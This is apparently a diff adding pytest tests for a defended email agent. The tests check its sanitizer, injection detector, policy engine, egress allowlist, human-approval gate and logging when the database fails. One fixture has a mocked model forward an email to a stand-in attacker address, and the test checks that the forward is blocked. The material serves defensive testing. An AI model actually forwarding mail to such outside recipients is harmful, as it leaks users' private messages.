@@ -5,14 +5,21 @@ from __future__ import annotations
 import tempfile
 from datetime import datetime
 
+from unittest.mock import MagicMock
+
 import pytest
 
 from src.agent.protected_agent import ProtectedAgent
 from src.defense.approval import ScriptedApproval
+from src.defense.detector import Detector
+from src.defense.egress import EgressAllowlist, EgressChecker
+from src.defense.policy import PolicyEngine
+from src.defense.sanitizer import Sanitizer
 from src.inbox.mock_inbox import MockInbox
 from src.llm.mock_llm import GullibleMockLLM, MockLLM
 from src.llm.client import LLMResponse
 from src.models.email import Email
+from src.models.tools import ToolCall
 from src.tools.audit_log import AuditLogger
 
 
@@ -107,3 +114,158 @@ class TestProtectedAgent:
         inbox.add(email)
         result = agent.run("Summarise.", email)
         assert result.email_id == email.id
+
+
+class TestProtectedAgentDI:
+    def test_default_dependency_initialization(self):
+        agent, _, _ = _agent()
+        assert isinstance(agent._sanitizer, Sanitizer)
+        assert isinstance(agent._detector, Detector)
+        assert isinstance(agent._policy, PolicyEngine)
+        assert isinstance(agent._egress_checker, EgressChecker)
+        assert agent._storage is None
+
+    def test_injected_components_are_invoked_and_persist_allowed(self):
+        inbox = MockInbox()
+        tmp = tempfile.NamedTemporaryFile(suffix=".jsonl", delete=False)
+        audit = AuditLogger(log_path=tmp.name)
+
+        sanitizer = MagicMock(wraps=Sanitizer())
+        detector = MagicMock(wraps=Detector())
+        policy_engine = MagicMock(wraps=PolicyEngine(audit))
+        egress_checker = MagicMock(wraps=EgressChecker())
+        storage = MagicMock()
+
+        llm = MockLLM([
+            LLMResponse(
+                text="",
+                tool_calls=[ToolCall(id="c1", name="read_email", arguments={"email_id": "benign_1"})],
+                usage={"total_tokens": 5},
+            ),
+            LLMResponse(text="Done.", tool_calls=[], usage={"total_tokens": 5}),
+        ])
+        email = _email(id="benign_1", label="benign", body_text="Hello team.", category=None)
+        inbox.add(email)
+
+        agent = ProtectedAgent(
+            llm=llm,
+            inbox=inbox,
+            audit=audit,
+            sanitizer=sanitizer,
+            detector=detector,
+            policy_engine=policy_engine,
+            egress_checker=egress_checker,
+            storage=storage,
+        )
+        res = agent.run("Read this email.", email)
+        assert res.success is True
+        sanitizer.process.assert_called_once()
+        detector.process.assert_called_once()
+        policy_engine.decide.assert_called_once()
+        egress_checker.check.assert_called_once()
+        storage.save_check.assert_called_once_with(
+            email_id="benign_1",
+            sender="attacker@evil.test",
+            detector_result="benign",
+            action_taken="allowed",
+        )
+
+    def test_malicious_email_and_unauthorized_recipient_record_blocked(self, tmp_path):
+        import json
+        al_path = tmp_path / "allowed.json"
+        al_path.write_text(json.dumps({"allowed_addresses": ["bob@acme.test"], "allowed_domains": []}), encoding="utf-8")
+
+        inbox = MockInbox()
+        tmp = tempfile.NamedTemporaryFile(suffix=".jsonl", delete=False)
+        audit = AuditLogger(log_path=tmp.name)
+        storage = MagicMock()
+        egress_checker = EgressChecker(allowlist=EgressAllowlist(path=al_path))
+
+        llm = MockLLM([
+            LLMResponse(
+                text="",
+                tool_calls=[ToolCall(id="c1", name="forward_email", arguments={"email_id": "e_bad", "to": "evil@attacker.test"})],
+                usage={"total_tokens": 5},
+            ),
+            LLMResponse(text="Blocked.", tool_calls=[], usage={"total_tokens": 5}),
+        ])
+        email = _email(id="e_bad", body_text="Normal text")
+        inbox.add(email)
+
+        agent = ProtectedAgent(
+            llm=llm,
+            inbox=inbox,
+            audit=audit,
+            approval=ScriptedApproval(answers=[True]),
+            ablate={"policy"},
+            egress_checker=egress_checker,
+            storage=storage,
+        )
+        res = agent.run("Forward email", email)
+        assert res.success is True
+        assert any(e.get("tool") == "EGRESS_BLOCKED:forward_email" for e in audit.read_all())
+        storage.save_check.assert_called_once_with(
+            email_id="e_bad",
+            sender="attacker@evil.test",
+            detector_result="benign",
+            action_taken="blocked",
+        )
+
+    def test_approval_required_denied_vs_approved(self, tmp_path):
+        import json
+        al_path = tmp_path / "allowed.json"
+        al_path.write_text(json.dumps({"allowed_addresses": ["bob@acme.test"], "allowed_domains": []}), encoding="utf-8")
+        egress_checker = EgressChecker(allowlist=EgressAllowlist(path=al_path))
+
+        for approved, expected_action in ((False, "blocked"), (True, "allowed")):
+            inbox = MockInbox()
+            tmp = tempfile.NamedTemporaryFile(suffix=".jsonl", delete=False)
+            audit = AuditLogger(log_path=tmp.name)
+            storage = MagicMock()
+            email = _email(id="e_app", label="benign", body_text="Please forward.", category=None)
+            inbox.add(email)
+            llm = MockLLM([
+                LLMResponse(
+                    text="",
+                    tool_calls=[ToolCall(id="c1", name="forward_email", arguments={"email_id": "e_app", "to": "bob@acme.test"})],
+                    usage={"total_tokens": 5},
+                ),
+                LLMResponse(text="Done.", tool_calls=[], usage={"total_tokens": 5}),
+            ])
+            agent = ProtectedAgent(
+                llm=llm,
+                inbox=inbox,
+                audit=audit,
+                approval=ScriptedApproval(answers=[approved]),
+                egress_checker=egress_checker,
+                storage=storage,
+            )
+            res = agent.run("Forward to bob@acme.test", email)
+            assert res.success is True
+            storage.save_check.assert_called_once_with(
+                email_id="e_app",
+                sender="attacker@evil.test",
+                detector_result="benign",
+                action_taken=expected_action,
+            )
+
+    def test_graceful_database_failure_does_not_break_agent(self, caplog):
+        storage = MagicMock()
+        storage.save_check.side_effect = RuntimeError("DB down")
+
+        inbox = MockInbox()
+        tmp = tempfile.NamedTemporaryFile(suffix=".jsonl", delete=False)
+        audit = AuditLogger(log_path=tmp.name)
+        email = _email(id="e_db", label="benign", body_text="Hello.", category=None)
+        inbox.add(email)
+
+        agent = ProtectedAgent(
+            llm=MockLLM([LLMResponse(text="OK", tool_calls=[], usage={"total_tokens": 5})]),
+            inbox=inbox,
+            audit=audit,
+            storage=storage,
+        )
+        res = agent.run("Summarize", email)
+        assert res.success is True
+        assert res.final_answer == "OK"
+        assert any("DB down" in r.message for r in caplog.records)
